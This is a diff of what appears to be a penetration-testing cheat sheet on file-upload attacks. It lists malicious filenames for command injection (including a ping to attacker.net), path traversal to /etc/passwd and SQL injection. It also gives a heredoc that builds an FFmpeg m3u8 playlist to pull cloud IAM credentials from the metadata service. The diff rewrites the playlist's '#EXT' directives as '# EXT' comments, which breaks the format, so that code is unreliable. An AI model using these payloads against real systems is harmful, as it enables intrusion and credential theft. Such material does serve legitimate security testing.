@@ -88,7 +88,7 @@ file.                 # trailing dot
 Malicious filenames can trigger vulnerabilities during processing or reflection:
 - **Command injection**: `; sleep 10;.jpg` or `|ping -c 10 attacker.net|.png`
 - **LFI/Traversal**: `../../../etc/passwd/logo.png`
-- **SQL injection**: `'sleep(10)-- -.jpg` or `' OR '1'='1`.jpg`
+- **SQL injection**: `'sleep(10)-- -.jpg` or `' OR '1'='1.jpg`
 - **DoS**: extremely long filename `AAAA...AAA999.png` (path buffer exhaustion)
 
 ### OpenRedirection via SVG
@@ -225,11 +225,11 @@ EOF
 ```bash
 # FFmpeg processes m3u8 playlists and fetches referenced segments
 cat > /tmp/ssrf.m3u8 << 'EOF'
-#EXTM3U
-#EXT-X-MEDIA-SEQUENCE:0
-#EXTINF:10.0,
+# EXTM3U
+# EXT-X-MEDIA-SEQUENCE:0
+# EXTINF:10.0,
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
-#EXT-X-ENDLIST
+# EXT-X-ENDLIST
 EOF
 
 # Also works with concat demuxer
